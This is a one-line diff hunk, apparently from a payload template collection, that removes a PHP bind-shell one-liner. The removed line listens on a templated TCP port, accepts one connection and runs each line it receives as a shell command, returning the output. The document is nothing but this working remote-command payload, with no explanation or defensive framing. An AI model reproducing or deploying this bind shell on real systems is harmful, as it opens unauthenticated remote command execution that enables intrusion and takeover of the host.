@@ -1,1 +1,0 @@
-php -r '$s=stream_socket_server("tcp://0.0.0.0:{{LPORT}}");$c=stream_socket_accept($s);while($l=fgets($c)){echo shell_exec($l);}'
